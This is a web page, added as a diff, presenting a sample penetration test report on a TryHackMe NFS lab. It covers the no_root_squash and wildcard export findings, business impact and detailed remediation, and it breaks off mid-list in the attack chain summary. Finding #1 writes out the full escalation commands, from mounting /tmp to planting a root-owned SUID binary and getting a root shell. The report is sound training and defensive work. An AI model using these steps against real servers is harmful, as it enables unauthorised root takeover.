@@ -1,0 +1,594 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>NFS no_root_squash penetration test report, R3Security</title>
+  <meta name="description" content="A sample penetration test report on a server with an NFS no_root_squash share: a summary for the owner, the proof and the fix.">
+  <link rel="canonical" href="https://securedbyr3.com/reports/shared-folder.html">
+  <meta property="og:site_name" content="R3Security">
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="Shared folder: an NFS penetration test report">
+  <meta property="og:description" content="A sample penetration test report on a server with an NFS no_root_squash share: a summary for the owner, the proof and the fix.">
+  <meta property="og:url" content="https://securedbyr3.com/reports/shared-folder.html">
+  <meta property="og:image" content="https://securedbyr3.com/img/share-the-way-in.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:image:alt" content="A drawing: one line finds the gap in each of three floors and reaches the shop at the bottom.">
+  <meta name="twitter:card" content="summary_large_image">
+  <!-- part: links -->
+  <meta name="theme-color" content="#701420">
+  <link rel="icon" href="/favicon.ico" sizes="32x32">
+  <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+  <link rel="apple-touch-icon" href="/apple-touch-icon.png">
+  <link rel="preload" href="/fonts/plex-sans-semibold.woff2" as="font" type="font/woff2" crossorigin>
+  <link rel="preload" href="/fonts/barlow-400.woff2" as="font" type="font/woff2" crossorigin>
+  <link rel="stylesheet" href="/css/base.css">
+  <link rel="stylesheet" href="/css/brand.css">
+  <script src="/js/site.js" defer></script>
+  <!-- /part: links -->
+  <script src="/js/pay.js" defer></script>
+  <script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@graph": [
+    {
+      "@type": "Report",
+      "@id": "https://securedbyr3.com/reports/shared-folder.html#report",
+      "headline": "Shared folder: an NFS penetration test report",
+      "description": "A Linux server that shares folders with one loose setting, tested and written up in full.",
+      "isAccessibleForFree": true,
+      "author": {
+        "@type": "Person",
+        "@id": "https://securedbyr3.com/about.html#tom",
+        "name": "Tom Griffin",
+        "url": "https://securedbyr3.com/about.html"
+      },
+      "publisher": {
+        "@type": "Organization",
+        "@id": "https://securedbyr3.com/#company",
+        "name": "R3Security",
+        "url": "https://securedbyr3.com/"
+      },
+      "mainEntityOfPage": "https://securedbyr3.com/reports/shared-folder.html"
+    }
+  ]
+}
+  </script>
+</head>
+<body data-name="Shared folder">
+  <!-- part: top -->
+  <a class="skip" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap bar">
+      <a class="logo" href="/"><svg viewBox="0 0 64 64" aria-hidden="true" focusable="false"><path class="logo-walls" d="M14 5V36M14 52V59M32 5V10M32 26V59M50 5V34M50 50V59"/><path class="logo-way" d="M1 44H23V18H41V42H63"/></svg>R3Security</a>
+      <button class="menu-btn" type="button" aria-expanded="false" aria-controls="site-nav">Menu</button>
+      <nav class="site-nav" id="site-nav" aria-label="Main">
+        <ul>
+          <li><a href="/reports.html">Sample reports</a></li>
+          <li><a href="/test.html">How a test goes</a></li>
+          <li><a href="/blog/">Blog</a></li>
+          <li><a href="/about.html">About</a></li>
+          <li><a href="/contact.html">Contact</a></li>
+          <li><a class="btn btn-primary" href="/request.html">Ask about a test</a></li>
+        </ul>
+      </nav>
+    </div>
+  </header>
+  <!-- /part: top -->
+  <!-- Written by a script from the report itself. Correct the report, not this page. -->
+  <main id="main">
+    <section class="open-page">
+      <div class="wrap">
+        <p class="kicker">Sample report</p>
+        <h1>Shared folder: an NFS penetration test report</h1>
+        <p class="lead">A Linux server that shares folders with one loose setting, tested and written up in full.</p>
+      </div>
+    </section>
+    <section class="band deep">
+      <div class="wrap one-report">
+        <p>A TryHackMe lab, January 2026. 3 weak spots, 2 of them critical.</p>
+        <div class="buy-go">
+          <p class="actions"><a class="btn btn-ink" href="/contact.html?about=Shared%20folder%20report" data-window="buy-shared-folder">Ask me for the PDF</a></p>
+          <p>Reading it here is free. <span data-offer hidden>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</span><span data-later hidden>The PDF is not for sale yet.</span></p>
+        </div>
+        <div class="report-text" id="report">
+<section class="page">
+<p class="page-top"><b>R3Security</b><span>Penetration test report</span></p>
+<h2 class="r-h1">Owner&rsquo;s summary</h2>
+<p class="r-system">Practice system: <b>Shared folder (NFS)</b></p>
+<p class="r-lab">A TryHackMe practice lab, a server made to be broken into. Not a customer&rsquo;s system. Tested January 19, 2026.</p>
+<section>
+<h3 class="r-h2">What I found</h3>
+<p>The server shared three folders over the network with one unsafe setting. I used it to become the server&rsquo;s administrator. The report explains three weak spots:</p>
+<ul class="r-spots">
+<li><span class="r-mark r-critical">Critical</span><span>The shared folders trust anyone who is administrator on their own computer. From my computer I put a small program into a shared folder and marked it as the administrator&rsquo;s. I ran it from an ordinary user&rsquo;s session on the server, and it made me administrator.</span></li>
+<li><span class="r-mark r-critical">Critical</span><span>The shares are open to every computer on the network. No list says who may connect.</span></li>
+<li><span class="r-mark r-high">High</span><span>Sensitive folders are among the ones shared.</span></li>
+</ul>
+</section>
+<section>
+<h3 class="r-h2">What it would mean for a business</h3>
+<p>In a real business set up this way, a person on the same network who has an ordinary sign-in on the server could take it over within minutes, with tools anyone can download. They could read every file, including customer data, financial records and passwords for other systems. They could lock the data with ransomware and move on to other computers.</p>
+</section>
+<section>
+<h3 class="r-h2">What to fix first</h3>
+<ol class="r-order">
+<li><b>Right away</b><span>Turn off the unsafe setting. Share only with named computers, not with everyone. Stop sharing folders that don&rsquo;t need it; the temporary folder should never be shared. Close the sharing ports to all but trusted networks.</span></li>
+<li><b>Next</b><span>Check whether someone has already used the gap: read the logs and search for planted programs.</span></li>
+<li><b>Later</b><span>Make shares read-only where possible.</span></li>
+</ol>
+</section>
+<p class="page-foot"><span>Tom Griffin, R3Security</span><span>Then the technical report, for whoever does the fixing</span></p>
+</section>
+<section class="page">
+<header class="r-cover">
+<p class="r-kicker">Practice lab report</p>
+<h2 class="r-h1">Security Assessment Report</h2>
+<p class="r-sub">NFS no_root_squash Misconfiguration - Educational Lab Environment Analysis</p>
+<p class="r-by">Conducted by <strong>R3Security</strong></p>
+<p class="r-by">Cybersecurity Engineer: Tom Griffin</p>
+</header>
+<div class="r-notice">
+<h3 class="r-h2">Important legal disclaimer</h3>
+<h4 class="r-h3">Educational and reference purposes only</h4>
+<p>This penetration test report is based on a controlled lab environment provided by TryHackMe for educational and training purposes. <strong>This is NOT a report of a real production environment.</strong> This document is intended solely as a reference template for organizations whose infrastructure configurations mirror the vulnerabilities identified in this lab scenario.</p>
+<p><strong>R3Security is not affiliated with, endorsed by, or connected to TryHackMe in any capacity.</strong> TryHackMe bears no responsibility for the content, findings, recommendations, or any use of this report. TryHackMe did not commission, review, approve, or participate in the creation of this assessment report.</p>
+<p><strong>Use of This Report:</strong> Recipients should use this report solely as educational reference material. Any implementation of security measures based on this report should be performed by qualified security professionals within your own authorized environment. R3Security assumes no liability for actions taken based on this educational documentation.</p>
+</div>
+<dl class="r-meta">
+<div><dt>Client</dt><dd>Ubuntu Server Environment</dd></div>
+<div><dt>Assessment date</dt><dd>January 19, 2026</dd></div>
+<div><dt>Target system</dt><dd>10.80.158.255 (TryHackMe Lab Environment)</dd></div>
+<div><dt>Assessment type</dt><dd>Educational Lab Analysis - NFS Misconfiguration</dd></div>
+<div><dt>Tester</dt><dd>Tom Griffin, R3Security</dd></div>
+<div><dt>Report status</dt><dd>Final</dd></div>
+</dl>
+<h3 class="r-h2">Executive Summary</h3>
+<p><strong>Lab Environment Context:</strong> This assessment was conducted within a TryHackMe educational lab environment designed to demonstrate Network File System (NFS) privilege escalation vulnerabilities. The findings documented herein reflect vulnerabilities intentionally configured within this training scenario.</p>
+<p>During my security assessment of this Ubuntu server lab environment, I identified a <strong>CRITICAL severity privilege escalation vulnerability</strong> that would allow a person on the network who has an ordinary sign-in to gain immediate root access through the exploitation of insecure NFS export configurations in a production environment with similar settings.</p>
+<p>The vulnerability stems from a catastrophic NFS misconfiguration where three network shares (<strong>/home/backup</strong>, <strong>/tmp</strong>, and <strong>/home/ubuntu/sharedfolder</strong>) are exported with the <strong>no_root_squash</strong> option enabled and accessible to all hosts (wildcard *). The no_root_squash option disables NFS&rsquo;s default security mechanism that maps the remote root user to the unprivileged nfsnobody account, instead allowing remote root users to maintain full root privileges when accessing the share. This enables attackers to create SUID root binaries on their own systems, transfer them to the NFS share, and execute them on the target for instant privilege escalation.</p>
+<p><strong>If your production environment mirrors this configuration,</strong> immediate emergency action is required. This vulnerability provides trivial remote root access requiring only minimal technical skill and an ordinary sign-in, and leaves minimal forensic evidence. Such a person can compromise the entire system within minutes.</p>
+<h3 class="r-h2">Risk Summary</h3>
+<div aria-label="Table" class="r-wide" role="group" tabindex="0"><table>
+<thead><tr><th>#</th><th>Finding</th><th>Severity</th><th class="r-n">CVSS Score</th><th>Status</th></tr></thead>
+<tbody>
+<tr><td>1</td><td>NFS no_root_squash Misconfiguration - Remote Root Access</td><td><span class="r-mark r-critical">Critical</span></td><td>9.8</td><td>Exploited</td></tr>
+<tr><td>2</td><td>NFS Exports Accessible to All Hosts (Wildcard)</td><td><span class="r-mark r-critical">Critical</span></td><td>9.1</td><td>Identified</td></tr>
+<tr><td>3</td><td>Sensitive Directories Exposed via NFS</td><td><span class="r-mark r-high">High</span></td><td>7.5</td><td>Identified</td></tr>
+</tbody>
+</table></div>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #1: NFS no_root_squash Misconfiguration Enables Remote Root Access</h4><span class="r-mark r-critical">Critical severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>A critical remote privilege escalation vulnerability exists in the Network File System (NFS) configuration. Three NFS shares are exported with the <strong>no_root_squash</strong> option enabled, which disables NFS&rsquo;s primary security control that normally maps remote root users to the unprivileged nfsnobody account. This misconfiguration allows a person on the network who has an ordinary sign-in on the server to create SUID root binaries on their own system, place them in the mounted NFS share, and execute them on the target system with full root privileges—achieving instant root access.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>NFS (Network File System) is a distributed file system protocol that allows remote systems to mount and access directories over a network as if they were local. By default, NFS implements a critical security mechanism called &ldquo;root squashing&rdquo; where the remote root user (UID 0) is automatically mapped to the unprivileged nfsnobody user, preventing remote root users from exercising root privileges on shared filesystems.</p>
+<p>The <strong>no_root_squash</strong> option explicitly disables this security control, allowing remote root users to maintain their root UID (0) when accessing the share. While this option has legitimate use cases in trusted environments, it becomes catastrophic when combined with world-accessible exports (wildcard *) and writable directories. An attacker can:</p>
+<ul>
+<li>Mount the NFS share from their own machine (where they have root access)</li>
+<li>Create a malicious binary that spawns a shell</li>
+<li>Set the binary&rsquo;s owner to root with SUID permissions on their machine</li>
+<li>Due to no_root_squash, these ownership and permission settings are preserved when accessed from the target</li>
+<li>Execute the SUID binary on the target system, instantly gaining root access</li>
+</ul>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: NFS Export Configuration Analysis</h6>
+<p>Examination of /etc/exports revealed three misconfigured NFS shares:</p>
+<pre tabindex="0">$ cat /etc/exports
+<span class="r-c"># /etc/exports: the access control list for filesystems which may be exported</span>
+<span class="r-c"># to NFS clients. See exports(5).</span>
+<span class="r-c"># VULNERABLE CONFIGURATIONS:</span>
+/home/backup * (rw,sync,insecure,no_root_squash,no_subtree_check)
+/tmp * (rw,sync,insecure,no_root_squash,no_subtree_check)
+/home/ubuntu/sharedfolder * (rw,sync,insecure,no_root_squash,no_subtree_check)
+<span class="r-c"># Configuration breakdown:</span>
+<span class="r-c"># * = accessible to ALL hosts (extremely dangerous)</span>
+<span class="r-c"># rw = read-write access</span>
+<span class="r-c"># no_root_squash = remote root maintains root privileges (CRITICAL VULNERABILITY)</span>
+<span class="r-c"># insecure = allows connections from ports above 1024</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Remote NFS Share Discovery</h6>
+<p>From my attack machine, I enumerated available NFS shares:</p>
+<pre tabindex="0">┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm]
+└─$ showmount -e 10.80.158.255
+Export list for 10.80.158.255:
+/home/ubuntu/sharedfolder * <span class="r-c"># Accessible to all hosts</span>
+/tmp * <span class="r-c"># World-writable, accessible to all</span>
+/home/backup * <span class="r-c"># Accessible to all hosts</span>
+<span class="r-c"># All three shares are exposed to ANY host on the network</span>
+<span class="r-c"># No IP restrictions or authentication required</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: NFS Share Mounting and SUID Binary Creation</h6>
+<p>I mounted the vulnerable /tmp share and prepared a malicious SUID binary:</p>
+<pre tabindex="0"><span class="r-c"># Create local directory to mount the share</span>
+┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm]
+└─$ mkdir okboomer
+<span class="r-c"># Mount the target's /tmp directory to my local directory</span>
+┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm/okboomer]
+└─$ sudo mount -o rw privesc.thm:/tmp /home/<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>/tryHackMeNotes/privEsc.thm/okboomer
+<span class="r-c"># Compile a simple shell-spawning binary</span>
+┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm/okboomer]
+└─$ gcc -static nfs.c -o nfs
+<span class="r-c"># -static flag ensures the binary works without external dependencies</span>
+<span class="r-c"># Set SUID and SGID bits (allows execution with owner privileges)</span>
+┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm/okboomer]
+└─$ chmod +s nfs
+<span class="r-c"># +s sets both SUID and SGID bits</span>
+<span class="r-c"># Change ownership to root (I have root on my own machine)</span>
+┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm/okboomer]
+└─$ sudo chown root:root nfs
+<span class="r-c"># Verify the permissions</span>
+┌──(<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>㉿kali)-[~/tryHackMeNotes/privEsc.thm/okboomer]
+└─$ ls -la nfs
+-rwsrwsr-x 1 root root 764312 Jan 19 17:30 nfs
+<span class="r-c"># ^^^ ^^^</span>
+<span class="r-c"># | |__ SGID bit set (s in group execute position)</span>
+<span class="r-c"># |______ SUID bit set (s in owner execute position)</span>
+<span class="r-c"># Owner: root - Due to no_root_squash, this is preserved on target!</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Root Shell Obtained</h6>
+<p>Executing the SUID binary on the target system granted immediate root access:</p>
+<pre tabindex="0"><span class="r-c"># From karen's SSH session on target</span>
+$ cd /tmp
+$ ./nfs
+root@ip-10-80-158-255:/tmp# whoami
+root
+<span class="r-c"># Instant privilege escalation from karen to root</span>
+<span class="r-c"># No root password required, no audit logs</span>
+<span class="r-c"># The SUID binary executed with root privileges due to preserved ownership</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Flag Retrieval Confirming Full Root Access</h6>
+<p>With root privileges, I accessed protected files to confirm complete system compromise:</p>
+<pre tabindex="0">root@ip-10-80-158-255:/tmp# cd /home/matt
+root@ip-10-80-158-255:/home/matt# ls -la
+total 12
+drwxr-xr-x 2 root root 4096 Jun 20 2021 .
+drwxr-xr-x 5 root root 4096 Jun 20 2021 ..
+-rw------- 1 root root 13 Jun 20 2021 flag7.txt <span class="r-c"># Only readable by root</span>
+root@ip-10-80-158-255:/home/matt# cat flag7.txt
+<span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+<span class="r-c"># Successfully accessed root-only files</span>
+<span class="r-c"># Full system compromise confirmed</span></pre>
+</div>
+<div class="r-evidence">
+<h6 class="r-h5">Understanding NFS Root Squashing</h6>
+<h6 class="r-h6">Default Secure Behavior (root_squash enabled):</h6>
+<p>When a remote user with UID 0 (root) accesses an NFS share, the NFS server automatically remaps this to the nfsnobody user (typically UID 65534), which has minimal privileges. This prevents remote root users from leveraging their local root access to compromise the NFS server.</p>
+<h6 class="r-h6">Vulnerable Behavior (no_root_squash enabled):</h6>
+<p>The remote root user maintains UID 0 when accessing the NFS share, granting full root privileges on the shared filesystem. File ownership and SUID bits created by the remote root user are preserved on the server, enabling trivial privilege escalation.</p>
+<h6 class="r-h6">Attack Flow:</h6>
+<p>1. Attacker has root on their own machine → 2. Mounts NFS share with no_root_squash → 3. Creates SUID root binary on their machine → 4. Binary appears on target with root ownership preserved → 5. Any user on target can execute it → 6. SUID binary runs with root privileges → 7. Instant root shell</p>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Trivial Remote Root Compromise:</strong> A person on the network who has an ordinary sign-in can achieve complete root access within minutes using publicly available tools and techniques. No root password or complex exploitation required.</li>
+<li><strong>Network-Wide Lateral Movement:</strong> Once one system is compromised via NFS, attackers can use it as a pivot point to attack other systems, potentially compromising the entire network infrastructure.</li>
+<li><strong>Data Breach and Exfiltration:</strong> Root access enables unrestricted reading of all files including databases, customer data, financial records, intellectual property, encryption keys, and credentials for other systems.</li>
+<li><strong>Persistence and Backdoors:</strong> Attackers can install kernel modules, modify system binaries, create hidden user accounts, and establish permanent backdoors that survive reboots and security updates.</li>
+<li><strong>Ransomware Deployment:</strong> Root access allows deployment of ransomware that can encrypt all data, modify backups, and demand payment for decryption keys.</li>
+<li><strong>Compliance Violations:</strong> NFS no_root_squash misconfigurations represent critical failures under security frameworks like PCI-DSS (Requirement 2.2), HIPAA Security Rule, and ISO 27001, potentially resulting in failed audits, regulatory fines, and loss of certifications.</li>
+<li><strong>Reputation and Trust Damage:</strong> Public disclosure of such an easily exploitable critical vulnerability can severely damage organizational reputation, customer trust, and competitive positioning.</li>
+<li><strong>Supply Chain Risk:</strong> If this system is part of a supply chain, compromise could affect downstream customers and partners, multiplying the impact.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>EMERGENCY: Disable no_root_squash Immediately (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Edit /etc/exports and remove no_root_squash option</span>
+sudo nano /etc/exports
+<span class="r-c"># Change FROM:</span>
+/tmp * (rw,sync,insecure,no_root_squash,no_subtree_check)
+<span class="r-c"># Change TO (root_squash is the secure default):</span>
+/tmp * (rw,sync,insecure,root_squash,no_subtree_check)
+<span class="r-c"># Or better yet, remove the line entirely if NFS export is unnecessary</span>
+<span class="r-c"># Apply changes immediately</span>
+sudo exportfs -ra
+<span class="r-c"># -r = re-export all directories</span>
+<span class="r-c"># -a = apply to all entries in /etc/exports</span>
+<span class="r-c"># Verify changes</span>
+sudo exportfs -v</pre>
+</li>
+<li><strong>EMERGENCY: Restrict NFS Access by IP (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Replace wildcard (*) with specific trusted IP addresses or networks</span>
+sudo nano /etc/exports
+<span class="r-c"># Change FROM (accessible to everyone):</span>
+/home/backup * (rw,sync,insecure,root_squash,no_subtree_check)
+<span class="r-c"># Change TO (accessible only to specific trusted hosts):</span>
+/home/backup 192.168.1.100(rw,sync,root_squash,no_subtree_check)
+/home/backup 10.0.2.0/24(rw,sync,root_squash,no_subtree_check)
+<span class="r-c"># Apply changes</span>
+sudo exportfs -ra
+<span class="r-c"># Verify configuration</span>
+sudo exportfs -v</pre>
+</li>
+<li><strong>EMERGENCY: Remove Unnecessary NFS Exports (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Audit which shares are actually needed</span>
+<span class="r-c"># /tmp should NEVER be exported via NFS - remove this immediately</span>
+sudo nano /etc/exports
+<span class="r-c"># Delete or comment out unnecessary exports, especially /tmp</span>
+<span class="r-c"># Apply changes</span>
+sudo exportfs -ra
+<span class="r-c"># Consider stopping NFS entirely if not required</span>
+sudo systemctl stop nfs-server
+sudo systemctl disable nfs-server</pre>
+</li>
+<li><strong>Immediate: Implement Firewall Rules (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Restrict NFS ports to trusted networks only</span>
+<span class="r-c"># NFS uses ports: 111 (portmapper), 2049 (nfs), random high ports</span>
+<span class="r-c"># Using UFW (Ubuntu Firewall):</span>
+<span class="r-c"># UFW uses the first rule that matches, so allow comes before deny</span>
+sudo ufw allow from 192.168.1.0/24 to any port 2049
+sudo ufw allow from 192.168.1.0/24 to any port 111
+sudo ufw deny 2049
+sudo ufw deny 111
+<span class="r-c"># Using iptables:</span>
+sudo iptables -A INPUT -p tcp --dport 2049 -s 192.168.1.0/24 -j ACCEPT
+sudo iptables -A INPUT -p tcp --dport 2049 -j DROP
+sudo iptables -A INPUT -p tcp --dport 111 -s 192.168.1.0/24 -j ACCEPT
+sudo iptables -A INPUT -p tcp --dport 111 -j DROP
+<span class="r-c"># Save rules permanently</span>
+sudo iptables-save &gt; /etc/iptables/rules.v4</pre>
+</li>
+<li><strong>Short-term: Forensic Analysis and Incident Response (P1 - Critical Priority)</strong>
+<p>Assume the system may have been compromised. Conduct forensic analysis to identify any unauthorized access, modified files, or backdoors. Review authentication logs (/var/log/auth.log), system logs, and NFS logs for suspicious activity. Check for unauthorized SUID binaries, hidden files in /tmp, modified system binaries, and unusual network connections. Consider taking the system offline for forensic imaging if evidence of active exploitation is found.</p>
+<pre tabindex="0"><span class="r-c"># Search for suspicious SUID files</span>
+find / -type f -perm -04000 -ls 2&gt;/dev/null | grep -v "/usr/bin\|/bin\|/usr/sbin"
+<span class="r-c"># Check for files modified in /tmp recently</span>
+find /tmp -type f -mtime -7 -ls
+<span class="r-c"># Review NFS logs (if available)</span>
+sudo journalctl -u nfs-server | tail -100
+<span class="r-c"># Check for suspicious processes</span>
+ps aux | grep -E 'nfs|shell|bash' | grep -v grep</pre>
+</li>
+<li><strong>Medium-term: Implement Read-Only Exports Where Possible (P2 - High Priority)</strong>
+<pre tabindex="0"><span class="r-c"># A share people only read from does not need to be writable</span>
+sudo nano /etc/exports
+<span class="r-c"># Change FROM (everyone, read and write):</span>
+/home/ubuntu/sharedfolder * (rw,sync,insecure,no_root_squash,no_subtree_check)
+<span class="r-c"># Change TO (trusted network, read-only):</span>
+/home/ubuntu/sharedfolder 192.168.1.0/24(ro,sync,root_squash,no_subtree_check)
+<span class="r-c"># Apply and verify</span>
+sudo exportfs -ra
+sudo exportfs -v</pre>
+</li>
+<li><strong>Medium-term: Refuse SUID Programs on Shared Folders (P2 - High Priority)</strong>
+<p>Keep shared folders on their own filesystem, mounted with the nosuid option. The server then ignores the SUID bit on every file stored there, so the program used in this finding would have run as the ordinary user and not as root. This is a second lock: root_squash stays on as well.</p>
+<pre tabindex="0"><span class="r-c"># Example line in /etc/fstab for a separate shared filesystem</span>
+/dev/sdb1 /srv/share ext4 defaults,nosuid,nodev 0 2</pre>
+</li>
+</ol>
+</section>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #2: NFS Exports Accessible to All Hosts (Wildcard)</h4><span class="r-mark r-critical">Critical severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>All three NFS shares are exported to the wildcard host (*). Any computer that can reach the server over the network may ask for the list of shares and mount them. The server does not check which computer is asking.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>Each line in /etc/exports names a folder and the hosts that may mount it. A host can be one address, a network range or a name. The asterisk matches every host. With standard NFS security (sec=sys), the server also trusts the user number that the connecting computer sends, so the host list is one of the few barriers in front of the files. Here that barrier is missing.</p>
+<p>The insecure option on the same lines removes one more check. By default the server accepts requests only from ports below 1024, which an ordinary user on a Unix system cannot open. With insecure, requests from any port are accepted.</p>
+<p>This finding made Finding #1 reachable. The no_root_squash setting gave my computer root&rsquo;s rights inside the share, and the wildcard let my computer connect in the first place.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Shares Offered to Every Host</h6>
+<p>The list of shares was given to my machine without a sign-in, and the /tmp share could then be mounted from it (see Finding #1):</p>
+<pre tabindex="0">└─$ showmount -e 10.80.158.255
+Export list for 10.80.158.255:
+/home/ubuntu/sharedfolder *
+/tmp *
+/home/backup *
+<span class="r-c"># The * after each folder means every host may mount it</span></pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Unauthorized Access:</strong> Any device on the network, including a visitor&rsquo;s laptop or an infected workstation, can reach the shared files.</li>
+<li><strong>Data Tampering:</strong> The shares are writable (rw), so files can be changed, replaced or deleted as well as read.</li>
+<li><strong>Larger Attack Surface:</strong> A weak spot in any one device on the network becomes a way to the server&rsquo;s files.</li>
+<li><strong>No Accountability:</strong> The server trusts what the connecting computer says about its user, so it is hard to prove afterwards who opened or changed a file.</li>
+<li><strong>Compliance Risk:</strong> Open file shares conflict with the access control requirements of frameworks such as PCI-DSS, HIPAA and ISO 27001.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>EMERGENCY: Replace the Wildcard with Named Hosts (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Name only the computers that need each share</span>
+sudo nano /etc/exports
+/home/backup 192.168.1.100(rw,sync,root_squash,no_subtree_check)
+<span class="r-c"># Leave out "insecure": the default, "secure", is the safer setting</span>
+sudo exportfs -ra
+<span class="r-c"># No line in this list should show &lt;world&gt; or *</span>
+sudo exportfs -v</pre>
+</li>
+<li><strong>Immediate: Test from a Computer That Is Not on the List (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># From a computer that should be refused</span>
+sudo mount -t nfs SERVER_ADDRESS:/home/backup /mnt
+<span class="r-c"># Expected: access denied by server while mounting</span></pre>
+</li>
+<li><strong>Short-term: Keep File Sharing on Its Own Network (P2 - High Priority)</strong>
+<p>Place the file server on a network segment that guests, phones and other untrusted devices cannot reach. Host lists rely on IP addresses, and an address can be borrowed by another device on the same segment, so the list should not stand alone.</p>
+</li>
+<li><strong>Medium-term: Require Real Sign-Ins for NFS (P2 - High Priority)</strong>
+<p>Use NFSv4 with Kerberos (sec=krb5p) for sensitive data. Each user then proves who they are, and the traffic is encrypted. This takes planning, because every client needs to join the same Kerberos realm.</p>
+</li>
+</ol>
+</section>
+<section class="r-finding">
+<header><h4 class="r-h3">Finding #3: Sensitive Directories Exposed via NFS</h4><span class="r-mark r-high">High severity</span></header>
+<h5 class="r-h4">Vulnerability description</h5>
+<p>The three exported folders are poor choices for sharing. They are a backup folder (/home/backup), the system&rsquo;s temporary folder (/tmp) and a folder inside a user&rsquo;s home (/home/ubuntu/sharedfolder). Each one can hold more than the people connecting to it need to see.</p>
+<h5 class="r-h4">Technical details</h5>
+<p>A backup often holds copies of files that are locked down everywhere else, so whoever reads the backup gets around those locks. The /tmp folder is used by many programs, and every user on the server can run files placed there, which is exactly what Finding #1 relied on. A folder under /home sits beside a person&rsquo;s own settings and keys, so a small mistake in the export line can share too much.</p>
+<p>This finding is marked Identified and not Exploited. My evidence covers /tmp only. The other two folders are listed from the server&rsquo;s own export settings, and this report makes no claim about what was inside them.</p>
+<div class="r-evidence">
+<h6 class="r-h5">Evidence: Folders Chosen for Sharing</h6>
+<p>The server&rsquo;s export settings name the three folders:</p>
+<pre tabindex="0">$ cat /etc/exports
+/home/backup * (rw,sync,insecure,no_root_squash,no_subtree_check)
+/tmp * (rw,sync,insecure,no_root_squash,no_subtree_check)
+/home/ubuntu/sharedfolder * (rw,sync,insecure,no_root_squash,no_subtree_check)</pre>
+</div>
+<h5 class="r-h4">Business impact</h5>
+<ul class="r-impact">
+<li><strong>Data Exposure:</strong> Backups can contain customer records, passwords and settings from every part of the business in one place.</li>
+<li><strong>Loss of Recovery:</strong> A writable backup share lets an attacker damage or encrypt the copies a business would need after ransomware.</li>
+<li><strong>A Place to Plant Files:</strong> A shared /tmp lets files from another computer land where every user on the server can run them.</li>
+<li><strong>Privacy Violations:</strong> Copies of personal data in a shared backup can turn one open folder into a reportable breach.</li>
+</ul>
+<h5 class="r-h4">Remediation steps</h5>
+<ol class="r-steps">
+<li><strong>EMERGENCY: Stop Sharing /tmp and the Backup Folder (P1 - Critical Priority)</strong>
+<pre tabindex="0"><span class="r-c"># Remove the /tmp and /home/backup lines</span>
+sudo nano /etc/exports
+sudo exportfs -ra
+sudo exportfs -v</pre>
+</li>
+<li><strong>Immediate: Review What Was Exposed (P1 - Critical Priority)</strong>
+<p>List what the shared folders hold. Treat any password or key found there as known to others and replace it. Compare the backups with an older copy that was kept elsewhere before trusting them.</p>
+</li>
+<li><strong>Short-term: Use One Folder Made for Sharing (P2 - High Priority)</strong>
+<pre tabindex="0"><span class="r-c"># A folder that holds only what is meant to be shared</span>
+sudo groupadd shareusers
+sudo mkdir -p /srv/share
+sudo chown root:shareusers /srv/share
+sudo chmod 2770 /srv/share
+<span class="r-c"># 2 = new files keep the group, 770 = owner and group only</span></pre>
+</li>
+<li><strong>Medium-term: Move Backups Out of Reach (P2 - High Priority)</strong>
+<p>Let the backup server collect the backups, so the computers being backed up have no way to write to or delete old copies. Encrypt them, keep one copy offline or in another place, and test a restore on a schedule.</p>
+</li>
+</ol>
+</section>
+<h3 class="r-h2">Attack Chain Summary</h3>
+<p>The following diagram illustrates how an attacker with basic user access can achieve complete system compromise:</p>
+<pre tabindex="0">[1] Initial Access (Low-Privileged User)
+    ↓
+    User "karen" session on the server over SSH
+
+[2] Enumeration Phase
+    ↓
+    Command: cat /etc/exports
+    Command: showmount -e 10.80.158.255
+    Discovery: 3 shares open to every host (Finding #2)
+    • /home/backup
+    • /tmp ← Writable, and usable by every local user (Finding #3)
